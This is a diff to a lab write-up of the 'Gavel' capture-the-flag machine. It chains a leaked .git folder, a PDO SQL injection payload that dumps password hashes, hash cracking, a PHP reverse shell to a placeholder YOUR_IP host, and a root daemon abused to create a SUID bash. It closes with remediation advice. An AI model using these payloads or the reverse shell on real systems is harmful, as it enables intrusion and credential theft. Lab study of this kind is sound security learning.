@@ -30,7 +30,7 @@ chain: [".git leak", "SQLi", "Rule engine RCE", "Auction daemon", "root"]
 
 ## Tools Used
 
-- nmap, ffuf, git-dumper, burpsuite, john, netcat, gavel-util
+- nmapfullscan, ffuf, git-dumper, burpsuite, john, netcat, gavel-util
 
 ## Setup / Notes
 
@@ -43,22 +43,36 @@ echo "<ip> gavel.htb" | sudo tee -a /etc/hosts
 ## Recon
 
 ```bash
-nmap -p- -sC -sV gavel.htb
+nmapfullscan 10.129.74.62
 ```
 
-![nmap: ports 22 and 80 open](/images/writeups/gavel/nmap.png)
+```
+Nmap scan report for 10.129.74.62
+Host is up (0.010s latency).
 
-Two ports: 22 (SSH) and 80 (HTTP). All attack surface is on the web app.
+PORT   STATE SERVICE VERSION
+22/tcp open  ssh     OpenSSH 8.9p1 Ubuntu 3ubuntu0.13 (Ubuntu Linux; protocol 2.0)
+| ssh-hostkey:
+|   256 1f:de:9d:84:bf:a1:64:be:1f:36:4f:ac:3c:52:15:92 (ECDSA)
+|_  256 70:a5:1a:53:df:d1:d0:73:3e:9d:90:ad:c1:aa:b4:19 (ED25519)
+80/tcp open  http    Apache httpd 2.4.52
+|_http-title: Did not follow redirect to http://gavel.htb/
+Service Info: Host: gavel.htb; OS: Linux; CPE: cpe:/o:linux:linux_kernel
+```
+
+The scan of the 100 most common UDP ports did not find an open one. That leaves SSH and a website, and I had no login for SSH, so everything had to come from the website.
 
 ---
 
 ## Enumeration
 
-Visiting `http://gavel.htb` shows a functional auction platform:
+`http://gavel.htb` is a working auction site where users bid on items:
 
 ![Gavel auction web app](/images/writeups/gavel/gavelwb1.png)
 
-### Discovering Hidden Endpoints
+### Look for what the site does not link to
+
+The site itself only shows the pages it wants me to see, so I let ffuf try common names. I added `.php`, because then it also finds the scripts.
 
 ```bash
 ffuf -w /usr/share/seclists/Discovery/Web-Content/common.txt \
@@ -70,17 +84,29 @@ Key finds:
 - `/inventory.php`: user inventory
 - `/.git/`: exposed Git repository
 
-### Dumping the Git Repository
+### Download the source code through .git
+
+The `.git` folder is where Git keeps the whole project, with every file and every earlier version. If the web server hands out that folder, I can rebuild the source code from it.
 
 ```bash
 git-dumper http://gavel.htb/.git/ ./gavel-source
 ```
 
-![git-dumper extracting source](/images/writeups/gavel/git-dumper.png)
+```
+[-] Testing http://gavel.htb/.git/HEAD [200]
+[-] Testing http://gavel.htb/.git/ [200]
+[-] Fetching .git recursively
+[-] Fetching http://gavel.htb/.gitignore [404]
+[-] http://gavel.htb/.gitignore responded with status code 404
+[-] Fetching http://gavel.htb/.git/ [200]
+[-] Fetching http://gavel.htb/.git/logs/ [200]
+[-] Fetching http://gavel.htb/.git/config [200]
+[...]
+```
 
-We now have the full PHP source. Never deploy `.git/` to production.
+Now I had the full PHP source, and I could look for mistakes by reading instead of guessing.
 
-### Understanding the SQL Injection Through Source Code
+### Find the SQL injection in the source
 
 The vulnerability is in `inventory.php`:
 
@@ -104,13 +130,13 @@ try {
 }
 ```
 
-By studying the code directly, you understand:
+This is what I read in that code:
 
 - **Where the hole is**: `$userId` is bound with a `?`, so on its own it's safe. `$sortItem` isn't. It gets wrapped in backticks and pasted straight into the query as a column name, before `prepare()` ever sees it. Placeholders can only protect values, not column names.
 
-- **The backtick handling**: The code strips backticks from `$sortItem`, so we can't simply break out of the column name. But it doesn't strip a `?`, and that turns out to be enough.
+- **The backtick handling**: The code strips backticks from `$sortItem`, so I can't simply break out of the column name. But it doesn't strip a `?`, and that turns out to be enough.
 
-- **Why `?` matters**: By default PDO doesn't send real prepared statements to MySQL. It emulates them: PDO scans the query for `?` itself and pastes in the quoted value. If we get a `?` into the column name and PDO mistakes it for a placeholder, our `user_id` lands in the middle of the column name instead of in the `WHERE`.
+- **Why `?` matters**: By default PDO doesn't send real prepared statements to MySQL. It emulates them: PDO scans the query for `?` itself and pastes in the quoted value. If I get a `?` into the column name and PDO mistakes it for a placeholder, my `user_id` lands in the middle of the column name instead of in the `WHERE`.
 
 - **The logic flow**: `sort=quantity` takes the first branch, where nothing is pasted into the query. Any other value reaches the second branch with `$col`, and that's the vulnerable one.
 
@@ -120,23 +146,19 @@ Back on `gavel.htb`, I made an account to test `/inventory.php`:
 
 ---
 
-## Exploit
+## Foothold: from SQL injection to a shell
 
 ![inventory.php](/images/writeups/gavel/inventory.png)
 
-### Crafting the SQL Injection Payload
+### Build the payload
 
-Now that you understand the vulnerability from reading the source code, it's time to exploit it. The goal is to dump the user credentials from the database, specifically targeting the `users` table where usernames and password hashes are stored.
-
-The payload you'll craft looks like this:
+My goal was the `users` table, because that is where the usernames and password hashes are. This is the full request:
 
 ```
 http://gavel.htb/inventory.php?user_id=x`+FROM+(SELECT+CONCAT(username,0x3a,password)+AS+`%27x`+from+users)y;--+-&sort=\?;--+-%00
 ```
 
-The two parameters work together: `sort` plants the fake placeholder, `user_id` is what gets pasted into it. Let's break down what's happening here, piece by piece:
-
-**The Payload Anatomy:**
+The two parameters work together: `sort` plants the fake placeholder, `user_id` is what gets pasted into it. I will take it apart piece by piece.
 
 ```
 &sort=\?;--+-%00
@@ -146,19 +168,19 @@ This becomes the column name, so the query PDO receives starts with ``SELECT `\?
 ```
 user_id=x`
 ```
-PDO pastes this value where our `?` was, wrapped in single quotes. Backticks mean nothing inside a string, so PDO doesn't escape them. MySQL, however, is still reading a column name at that point, and our backtick closes it. The column is now called `\'x`: the backslash from `sort`, the quote PDO added, and our `x`.
+PDO pastes this value where my `?` was, wrapped in single quotes. Backticks mean nothing inside a string, so PDO doesn't escape them. MySQL, however, is still reading a column name at that point, and my backtick closes it. The column is now called `\'x`: the backslash from `sort`, the quote PDO added, and my `x`.
 
 ```
 +FROM+(SELECT+CONCAT(username,0x3a,password)+AS+`%27x`+from+users)y;
 ```
-This is the part that does the work. We bring our own `FROM` with a subquery that pulls `username` and `password` from the `users` table, joined with a colon (`0x3a` is the hex code for `:`). The outer query asks for a column called `\'x`, so the subquery has to return one with that exact name. That's what the `%27` (`'`) is for: PDO escapes it to `\'`, and the alias becomes `\'x` too.
+This is the part that does the work. I bring my own `FROM` with a subquery that pulls `username` and `password` from the `users` table, joined with a colon (`0x3a` is the hex code for `:`). The outer query asks for a column called `\'x`, so the subquery has to return one with that exact name. That's what the `%27` (`'`) is for: PDO escapes it to `\'`, and the alias becomes `\'x` too.
 
 ```
 --+-
 ```
 This is an SQL comment. It hides the closing quote PDO adds and everything left of the original query.
 
-### Why This Works
+### Why this works
 
 The original query was supposed to be:
 
@@ -166,75 +188,98 @@ The original query was supposed to be:
 SELECT `item_name` FROM inventory WHERE user_id = ? ORDER BY item_name ASC
 ```
 
-But after PDO has filled in our value, MySQL receives this:
+But after PDO has filled in my value, MySQL receives this:
 
 ```sql
 SELECT `\'x` FROM (SELECT CONCAT(username,0x3a,password) AS `\'x` from users)y;-- -';-- -<NUL>` FROM inventory WHERE user_id = ? ORDER BY item_name ASC
 ```
 
-Everything after the first `-- -` is a comment. MySQL runs our subquery and the page shows the credentials as if they were inventory items.
+Everything after the first `-- -` is a comment. MySQL runs my subquery and the page shows the credentials as if they were inventory items.
 
-### Executing the Attack
+### Read the hash from the page
 
-Go to your browser and put the URL with the SQLi in. The database executes the subquery and returns credentials in the page:
+I opened that URL in the browser, and the page shows the username and the hash:
 
 ![SQLi successful: auctioneer hash dumped](/images/writeups/gavel/sqli-succ.png)
 
-The hash is bcrypt (`$2y$` prefix).
+The hash starts with `$2y$`, so it is bcrypt.
 
-### Crack the Hash
+### Crack the hash
 
 ```bash
 john --format=bcrypt --wordlist=/usr/share/wordlists/rockyou.txt auctioneer.hash
 ```
 
-Password cracked. Log in at `http://gavel.htb/admin.php`.
+John found the password, and `auctioneer` could log in at `http://gavel.htb/admin.php`.
 
-### PHP RCE via Edit Rule
+### Turn an auction rule into a shell
 
-The admin panel has an "edit rule" field that's executed server-side as PHP:
+The admin panel lets me edit the rule of an auction. A rule decides if a bid is valid, and it is a piece of PHP that the server runs with every bid. So whoever may edit a rule may run code on the server.
 
 ![Admin panel](/images/writeups/gavel/webadmin.png)
 
 ![Edit rule field](/images/writeups/gavel/setting.png)
 
-In the edit rule field, paste a reverse shell:
+I replaced the rule with a reverse shell:
 
 ```php
 system('bash -c "bash -i >& /dev/tcp/YOUR_IP/4444 0>&1"'); return true;
 ```
 
-The page refreshes every second. Paste quickly and click Edit. Set up your listener:
+The page refreshes every second, so I had to paste and click Edit quickly. Then I started a listener:
 
 ```bash
 nc -lvnp 4444
 ```
 
-Place a bid on the auction where you set the rule. The PHP executes when the bid is processed:
+When I placed a bid on that auction, the server ran my rule:
 
-![shell as www-data](/images/writeups/gavel/www%20data.png)
-
-Switch to `auctioneer`:
-
-```bash
-su auctioneer  # use the cracked password
+```
+Listening on 0.0.0.0 4444
+Connection received on 10.129.74.62 39676
+bash: cannot set terminal process group (1059): Inappropriate ioctl for device
+bash: no job control in this shell
+www-data@gavel:/var/www/html/gavel/includes$
 ```
 
-![user.txt as auctioneer](/images/writeups/gavel/user.png)
+`www-data` is only the account of the web server. `auctioneer` also exists as a user on the machine, so I tried the cracked password there too, and it was the same.
+
+```bash
+su auctioneer
+```
+
+```
+auctioneer@gavel:/var/www/html/gavel/includes$ cd /home/auctioneer
+auctioneer@gavel:~$ ls
+user.txt
+```
 
 ---
 
-## Privilege Escalation: YAML Rule Engine
+## Privilege Escalation: the auction daemon
 
-In `/opt/gavel/` there's a `sample.yaml` showing how the auction daemon works:
+### Why this works
 
-![sample.yaml](/images/writeups/gavel/sample-yaml.png)
+In `/opt/gavel/` there is a `sample.yaml` that shows how a new auction item is submitted:
 
-The daemon runs as root and evaluates the `rule` field as PHP. The config at `/opt/gavel/.config/php/php.ini` restricts `system()` via `disable_functions`, but we can overwrite it using the same rule engine.
+```yaml
+---
+item:
+  name: "Dragon's Feathered Hat"
+  description: "A flamboyant hat rumored to make dragons jealous."
+  image: "https://example.com/dragon_hat.png"
+  price: 10000
+  rule_msg: "Your bid must be at least 20% higher than the previous bid and sado isn't allowed to buy this item."
+  rule: "return ($current_bid >= $previous_bid * 1.2) && ($bidder != 'sado');"
+```
 
-### Step 1: Remove PHP Restrictions
+There is the same `rule` field again, but this time a daemon reads it, and that daemon runs as root.
 
-Create a YAML that overwrites `php.ini`:
+The owner did think of this. The file `/opt/gavel/.config/php/php.ini` blocks functions such as `system()` for these rules. But writing files is still allowed, and root may write everywhere, also in that same `php.ini`. So the first rule removes the restrictions, and the second one uses the freedom.
+
+### Remove the PHP restrictions
+
+The first item overwrites `php.ini`:
 
 ```bash
 cat << 'EOF' > fix_ini.yaml
@@ -249,14 +294,16 @@ EOF
 /usr/local/bin/gavel-util submit /home/auctioneer/fix_ini.yaml
 ```
 
-Bid on the "fixini" auction in the web UI to trigger the rule. Verify:
+I placed a bid on the "fixini" auction on the website, so the rule ran. Then I checked the result:
 
 ```bash
 cat /opt/gavel/.config/php/php.ini
 # disable_functions= and open_basedir= should now be empty
 ```
 
-### Step 2: Create SUID bash
+### Let root make a copy of bash
+
+The second item copies bash and gives it the SUID bit. A program with that bit runs with the rights of its owner, and the owner is root.
 
 ```bash
 cat << 'EOF' > rootshell.yaml
@@ -271,7 +318,7 @@ EOF
 /usr/local/bin/gavel-util submit /home/auctioneer/rootshell.yaml
 ```
 
-Bid on the "rootshell" auction. The daemon (running as root) executes `system()` and creates a SUID bash:
+After a bid on the "rootshell" auction the file was there:
 
 ```bash
 ls -l /opt/gavel/rootbash
@@ -280,13 +327,16 @@ ls -l /opt/gavel/rootbash
 
 ```bash
 /opt/gavel/rootbash -p
-id
-# uid=1001(auctioneer) gid=1001(auctioneer) euid=0(root)
 ```
 
-![root shell via SUID bash](/images/writeups/gavel/root.png)
+Without `-p`, bash drops the extra rights when it starts.
 
-![root.txt](/images/writeups/gavel/pwned.png)
+```
+rootbash-5.1# id
+uid=1001(auctioneer) gid=1002(auctioneer) euid=0(root) groups=1002(auctioneer),1001(gavel-seller)
+rootbash-5.1# ls /root/
+root.txt  scripts
+```
 
 ---
 
@@ -296,7 +346,15 @@ id
 - Prepared statements only protect values, not identifiers. Check column names against an allowlist, and turn off PDO's emulated prepares (`PDO::ATTR_EMULATE_PREPARES`)
 - "Rule engines" that execute user-controlled strings are RCE primitives; treat them accordingly
 - php.ini sandboxing is only effective if the config file itself is unwritable
-- SUID copies of `/bin/bash` are a one-step persistent root escalation, audit for them regularly
+- A SUID copy of `/bin/bash` keeps working after the bug is fixed, so it has to be removed as well
+
+If this were a real network, I would advise the owner to:
+
+- Keep `.git` out of the web folder, and treat everything that was in it as leaked
+- Check `sort` against a fixed list of column names
+- Replace the PHP rules with a small set of fixed options, such as a minimum increase in percent
+- Run the daemon as its own user instead of root, with a `php.ini` that this user cannot change
+- Use a different password for the website and the Linux account
 
 ## References
 
